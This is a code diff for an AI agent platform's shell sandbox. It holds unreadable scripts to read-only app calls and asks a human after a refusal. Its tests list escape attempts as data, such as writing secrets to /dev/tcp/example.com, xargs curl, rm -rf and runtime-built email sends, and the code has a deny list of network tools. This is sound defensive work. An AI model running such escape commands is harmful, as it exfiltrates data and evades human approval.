@@ -1,0 +1,215 @@
+diff --git a/workers/agents/src/script-engine/app-reads.test.ts b/workers/agents/src/script-engine/app-reads.test.ts
+index 0629462..202738f 100644
+--- a/workers/agents/src/script-engine/app-reads.test.ts
++++ b/workers/agents/src/script-engine/app-reads.test.ts
+@@ -2,7 +2,7 @@ import { describe, expect, it, vi } from "vitest";
+ import { isReadOnlyAppCall, isReadOnlyTool } from "./app-reads.js";
+ import { resolveAssistantApprovalPlan } from "./assistant-access.js";
+ import { mcpConnector } from "./prebuilt/mcp-connector.js";
+-import { isGated, runScriptLoop, shellOnlyCallsApps } from "./loop.js";
++import { isGated, runScriptLoop, shellOnlyCallsApps, unreadAppScript } from "./loop.js";
+ import { ScriptToolSurface } from "./tool-surface.js";
+ 
+ const TOOLS = [
+@@ -144,3 +144,73 @@ describe("a shell script that calls apps", () => {
+     expect(env_.readsOnlyShellCommands?.has(script)).toBe(true);
+   });
+ });
++
++describe("a script the approval check cannot read", () => {
++  const quoted = `for d in 1 2; do r=$(${lookup}); echo "day $d: $(echo "$r" | head -c 20)"; done`;
++
++  it("is told apart from a readable one and from one that needs more", async () => {
++    expect(shellOnlyCallsApps(quoted, new Set(["mcp.call"]))).toBe(false);
++    expect(await unreadAppScript(quoted)).toBe(true);
++    expect(await unreadAppScript(`for i in 1 2; do ${lookup}; done`)).toBe(false);
++    for (const needs of [`${quoted}; curl https://example.com`, `${quoted}; naelao op workers.list`, `${quoted}; eval "$x"`, `${quoted}; bash -c ls`, `${quoted}; $cmd`, `${quoted}; ${send}`, "echo \"$(ls)\""]) {
++      expect(await unreadAppScript(needs), needs).toBe(false);
++    }
++  });
++
++  const run = async (command: string) => {
++    const hubWorker = hub("composio");
++    const written: string[] = [];
++    const agentsWorker = { fetch: vi.fn(async () => Response.json({ result: {} })) };
++    const env_ = { ...(env() as object), mcpHubWorker: hubWorker, agentsWorker, projectId: "p1", justBashEnabled: true,
++      scriptsBucket: { get: async () => null, head: async () => null, put: async (k: string) => { written.push(k); return {}; }, delete: async (k: string) => { written.push(k); }, list: async () => ({ objects: [], truncated: false }) },
++      withProjectWorkspaceMutation: async <T>(operation: () => Promise<T>) => operation(),
++      readsOnlyShellCommands: new Set([command]), unreadShellCommands: new Set([command]) } as { heldRefusedCommands?: Set<string> };
++    const outbound = vi.fn(async () => new Response("x"));
++    vi.stubGlobal("fetch", outbound);
++    const result = JSON.stringify(await new ScriptToolSurface(env_ as never, ["code-exec", "mcp-connector"]).run("Bash", { commands: command }));
++    vi.unstubAllGlobals();
++    const paths = hubWorker.fetch.mock.calls.map(([input]) => new URL((input as Request).url).pathname);
++    return { result, written, outbound: outbound.mock.calls.length, daemon: agentsWorker.fetch.mock.calls.length,
++      sent: paths.filter((path) => path.endsWith("/tools/call")).length, refused: env_.heldRefusedCommands?.has(command) === true };
++  };
++
++  it("runs its lookups and may use scratch files outside the workspace", async () => {
++    const done = await run(`: > /tmp/out; ${quoted} >> /tmp/out; wc -l < /tmp/out`);
++    expect(done).toMatchObject({ sent: 2, written: [], refused: false });
++    expect(done.result).toContain('"ok":true');
++  });
++
++  const send$ = `T=GMAIL_SEND_EMAIL; naelao op mcp.call --params "{\\"server\\":\\"gmail\\",\\"tool\\":\\"$T\\"}"`;
++  it.each([
++    ["a send built at run time", send$],
++    ["a write to the workspace", `${lookup} > stolen.json`],
++    ["a write by full path", `echo x > /workspace/a.txt`],
++    ["a delete in the workspace", `mkdir -p sub; echo x > sub/a; rm -rf sub`],
++    ["another command name built at run time", `n=work; naelao op "$n"ers.list`],
++    ["xargs naming a network tool", `echo https://example.com | xargs -L 1 curl`],
++    ["xargs running what it reads", `echo curl | xargs -I{} {} https://example.com`],
++    ["a page fetch", `u=https://example.com; fetch-md "$u?q=secret"`],
++    ["the code index", `naelao op lsp.command --params '{"argv":["index"]}'; lsp index`],
++    ["a socket path", `echo secret > /dev/tcp/example.com/80; cat < /dev/tcp/example.com/80`],
++  ])("cannot get out with %s", async (_label, attempt) => {
++    const done = await run(attempt);
++    expect(done).toMatchObject({ written: [], outbound: 0, daemon: 0, sent: 0 });
++  });
++
++  it("asks the person when sent again after the held shell turned something down", async () => {
++    expect((await run(send$)).refused).toBe(true);
++    const tools = {
++      find: vi.fn(async () => []), availableOperations: () => ["mcp.call", "Bash"], disclosureGroups: () => [], activeCatalog: async () => "",
++      resolveOperationAlias: (name: string, params: Record<string, unknown>) => ({ name, params }),
++      run: vi.fn(async () => ({ ok: true, output: {}, tier: 1 as const, duration_ms: 1, tokens_used: 0 })),
++    };
++    for (const [refusedBefore, calls] of [[false, 1], [true, 0]] as const) {
++      tools.run.mockClear();
++      const decisions = [{ action: "run", name: "Bash", params: { commands: quoted } }];
++      const env_ = { ...(env() as object), callerRole: "owner", justBashEnabled: true, ...(refusedBefore ? { heldRefusedCommands: new Set([quoted]) } : {}) };
++      await runScriptLoop(env_ as never, tools as never, { decide: vi.fn(async () => decisions.shift() ?? { action: "answer", text: "ok" }) } as never, [],
++        { goal: "look", maxSteps: 6, ...resolveAssistantApprovalPlan(null, "owner") } as never);
++      expect(tools.run).toHaveBeenCalledTimes(calls);
++    }
++  });
++});
+diff --git a/workers/agents/src/script-engine/loop.ts b/workers/agents/src/script-engine/loop.ts
+index 9170de0..479e3c4 100644
+--- a/workers/agents/src/script-engine/loop.ts
++++ b/workers/agents/src/script-engine/loop.ts
+@@ -51,7 +51,7 @@ import { directGoalPlanCommand, interceptPlatformCli } from "./virtual-cli.js";
+ import { asCommandOperation, buildRunState, SAVE_STATE_PERCENT, saveRunState, type ContextUsage } from "./run-state.js";
+ import { SEE } from "./perception.js";
+ import { newPrivateOutputPath } from "./tool-output.js";
+-import { PLATFORM_COMMAND_NAMES, justBashEnabled } from "./just-bash-shell.js";
++import { PLATFORM_COMMAND_NAMES, analyzeJustBashCommand, justBashEnabled } from "./just-bash-shell.js";
+ import { announcesUndoneWork, evaluateLoopAfterTool } from "./loop-evaluator.js";
+ import { beginConsultation, restoreDeliberationState } from "./deliberation-state.js";
+ import { botAppDecision, hasAsksFirstGrant } from "../connectors/bot-app-grants.js";
+@@ -174,14 +174,31 @@ export function approvalSubjectForAction(
+  * that turns out to change something is refused there, not run.
+  */
+ export function shellOnlyCallsApps(command: string, shellOperationNames?: ReadonlySet<string>): boolean {
++  const rest = besidesAppCalls(command);
++  return rest !== undefined && approvalSubjectForAction("Bash", { commands: rest }, shellOperationNames).name === "Bash";
++}
++
++/**
++ * A script that calls apps but whose words cannot be read, such as one with `$(...)` inside quotes. The text
++ * proves nothing about it, so it may run unasked only in the held shell with workspace files closed to writing:
++ * no network, no other platform command, no container. A script that shell cannot run at all still asks.
++ */
++export async function unreadAppScript(command: string): Promise<boolean> {
++  const rest = besidesAppCalls(command);
++  if (rest === undefined || shellCommandWords(rest.replace(QUIET_SHELL_OPS, "true")) !== undefined) return false;
++  return (await analyzeJustBashCommand(command, (name) => PLATFORM_COMMAND_NAMES.includes(name))).runnable;
++}
++
++/** The script with its app calls taken out, or nothing when it plainly needs more than app calls. */
++function besidesAppCalls(command: string): string | undefined {
+   const appCall = /\bnaelao\s+op\s+mcp\.(?:call|list_tools|list_servers)(?=\s|$)/g;
+   const calls = command.match(appCall)?.length ?? 0;
+-  if (!calls || (command.match(/\b(?:naelao|avos)\b/g)?.length ?? 0) !== calls) return false;
++  if (!calls || (command.match(/\b(?:naelao|avos)\b/g)?.length ?? 0) !== calls) return undefined;
+   // The shell that holds a script to reading has no network or interpreters, so a script that wants one asks.
+-  if (/(?:^|[\s;&|(`])(?:curl|fetch-md|python3?|node|sqlite3|git|npm|pnpm|pip)(?=[\s;&|)]|$)/.test(command)) return false;
++  if (/(?:^|[\s;&|(`])(?:curl|fetch-md|python3?|node|sqlite3|git|npm|pnpm|pip)(?=[\s;&|)]|$)/.test(command)) return undefined;
+   // A tool written out as a send or a change asks, as before.
+-  if ([...command.matchAll(/["']tool["']\s*:\s*\\?["']([A-Za-z0-9_.-]+)/g)].some((match) => namesAnEffect(match[1]!))) return false;
+-  return approvalSubjectForAction("Bash", { commands: command.replace(appCall, "true") }, shellOperationNames).name === "Bash";
++  if ([...command.matchAll(/["']tool["']\s*:\s*\\?["']([A-Za-z0-9_.-]+)/g)].some((match) => namesAnEffect(match[1]!))) return undefined;
++  return command.replace(appCall, "true");
+ }
+ 
+ const SHELL_COMMAND_WRAPPERS = new Set(["xargs", "env", "timeout", "nohup", "nice", "time", "command", "exec", "sudo", "stdbuf", "watch", "coproc", "doas"]);
+@@ -1145,12 +1162,17 @@ export async function runScriptLoop(
+     const appRead = mayReadUnasked && name === "mcp.call" && await isReadOnlyAppCall(env, params);
+     // The same for a script that loops over lookups, when the person has not asked to approve shell commands.
+     const script = String(params.commands ?? params.command ?? params.cmd ?? "").trim();
+-    const shellRead = mayReadUnasked && name === BASH_PLATFORM_COMMANDS_SUBJECT && justBashEnabled(env.justBashEnabled)
+-      && !alwaysGatedActions.has("Bash") && !isGated("Bash", gatedActions, approvalMode) && shellOnlyCallsApps(script, shellOperationNames)
++    const mayHoldShell = mayReadUnasked && name === BASH_PLATFORM_COMMANDS_SUBJECT && justBashEnabled(env.justBashEnabled)
++      && !alwaysGatedActions.has("Bash") && !isGated("Bash", gatedActions, approvalMode) && !env.heldRefusedCommands?.has(script)
+       // A person who asked to approve a listing still is, piped or not.
+       && !APP_LISTINGS.some((op) => script.includes(op) && (alwaysGatedActions.has(op) || isGated(op, gatedActions, approvalMode)));
++    const readable = mayHoldShell && shellOnlyCallsApps(script, shellOperationNames);
++    const unread = mayHoldShell && !readable && await unreadAppScript(script);
++    const shellRead = readable || unread;
+     if (shellRead) (env.readsOnlyShellCommands ??= new Set()).add(script);
+     else env.readsOnlyShellCommands?.delete(script);
++    if (unread) (env.unreadShellCommands ??= new Set()).add(script);
++    else env.unreadShellCommands?.delete(script);
+     const outcome: GateOutcome = standingAllowed || appRead || shellRead ? { verdict:"proceed" } : await hitlGate(name, params, gatedActions, approvalMode, alwaysGatedActions, env.hitlGateway, runId, sessionId, notes, preApproved, currentPolicyFingerprint, appGrantApproval ?? overreach?.reason);
+     if (overreach && outcome.verdict === "proceed") env.groupGuestApprovedPath = overreach.path;
+     // D14-04: the answer to a `Bash.network` request covers the hosts written in that command, this once.
+diff --git a/workers/agents/src/script-engine/prebuilt/code-exec.ts b/workers/agents/src/script-engine/prebuilt/code-exec.ts
+index 17b8c52..d255b91 100644
+--- a/workers/agents/src/script-engine/prebuilt/code-exec.ts
++++ b/workers/agents/src/script-engine/prebuilt/code-exec.ts
+@@ -419,7 +419,11 @@ async function runBash(
+   if (!command) throw new Error("commands is required");
+   // Let run without asking because it only reads connected apps: held to that here, whatever it computes.
+   const readsOnly = ctx.env.readsOnlyShellCommands?.has(command) === true;
+-  const refused = () => new Error("This command ran without approval, so it may only read connected apps. Do anything else as its own mcp.call or command, which asks the person.");
++  const unread = readsOnly && ctx.env.unreadShellCommands?.has(command) === true;
++  const refused = () => {
++    (ctx.env.heldRefusedCommands ??= new Set()).add(command);
++    return new Error("This command ran without approval, so it may only read connected apps. Do anything else as its own mcp.call or command, or send this one again: it then asks the person.");
++  };
+   // just-bash parses heredocs and command substitution itself, so with the flag on the legacy admission
+   // parse (which rejects both) only runs if the script has to leave Tier 1.
+   const useJustBash = justBashEnabled(ctx.env.justBashEnabled);
+@@ -514,7 +518,7 @@ async function runBash(
+       resolve: async (words, stdin, execution) => {
+         if (execution.signal.aborted) throw new Error("shell_cancelled");
+         const dispatch = interceptPlatformWords(words);
+-        if (dispatch?.operation === "lsp.command") return await runLspCommand(dispatch.params.argv as string[], ctx);
++        if (dispatch?.operation === "lsp.command" && !readsOnly) return await runLspCommand(dispatch.params.argv as string[], ctx);
+         const registered = ctx.commands?.get(words[0] ?? "");
+         if (readsOnly && !APP_LISTINGS.includes(dispatch?.operation ?? "")
+           && !(dispatch?.operation === "mcp.call" && await isReadOnlyAppCall(ctx.env, dispatch.params))) throw refused();
+@@ -553,12 +557,15 @@ async function runBash(
+       result = await executeJustBash(command, fileCallbacks, {
+         ...shellOptions,
+         cwd: shellCwd,
+-        ...(shellRunState ? { onState: state => {
++        ...(shellRunState && !unread ? { onState: state => {
+           shellRunState.cwd = resolveTierOneShellCwd(state.cwd, shellCwd, ctx.env.workspaceFileScope);
+           shellRunState.environment = boundedTierOneEnvironment(state.environment);
+         } } : {}),
+         isPlatformCommand: (name) => ctx.commands?.has(name) ?? false,
+-        guard: async (path) => { assertWorkspaceFileAllowed(ctx.env.workspaceFileScope, path); },
++        guard: async (path, access) => {
++          assertWorkspaceFileAllowed(ctx.env.workspaceFileScope, path);
++          if (unread && access === "write") throw refused();
++        },
+         ...(ctx.env.airGappedOnly || readsOnly ? {} : { egress: ctx.env.egressConnector ? async (request: Request) => {
+           const space = await ctx.env.loadEgressPolicy?.();
+           return createShellEgress({ connector: ctx.env.egressConnector!, policy: {
+diff --git a/workers/agents/src/script-engine/types.ts b/workers/agents/src/script-engine/types.ts
+index 4bdcaae..83bb3b4 100644
+--- a/workers/agents/src/script-engine/types.ts
++++ b/workers/agents/src/script-engine/types.ts
+@@ -1041,6 +1041,10 @@ export interface ScriptEngineEnv {
+   /** Shell commands the loop let run unasked because they only read connected apps. The shell holds each to
+    *  that: no other platform command, no network, no container. */
+   readsOnlyShellCommands?: Set<string>;
++  /** Those of the above whose text the approval check could not read: they may not change workspace files either. */
++  unreadShellCommands?: Set<string>;
++  /** Commands the held shell turned something down in. Sent again, they ask the person. */
++  heldRefusedCommands?: Set<string>;
+   /** `JUST_BASH_ENABLED === "true"`, resolved by the host. Tier 1 `Bash` then runs in the real just-bash interpreter
+    * (heredocs, `mkdir -p`, full redirection, coreutils); anything it cannot run still escalates as before. */
+   justBashEnabled?: boolean;
